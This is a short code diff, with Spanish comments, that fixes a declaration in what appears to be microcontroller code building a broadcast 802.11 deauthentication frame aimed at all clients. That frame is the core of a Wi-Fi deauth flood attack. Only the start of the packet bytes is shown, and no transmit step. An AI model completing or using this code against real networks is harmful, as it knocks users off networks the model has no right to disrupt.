@@ -19,7 +19,7 @@ void setup() {
 
 void loop() {
     // Estructura de paquete Deauth Broadcast estándar
-    static uint8_t deauthPacket = {
+    static uint8_t deauthPacket[] = {
         0xC0, 0x00, 0x00, 0x00, 
         0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, // Destino (Broadcast)
         0x00, 0x00, 0x00, 0x00, 0x00, 0x00, // Origen aleatorio
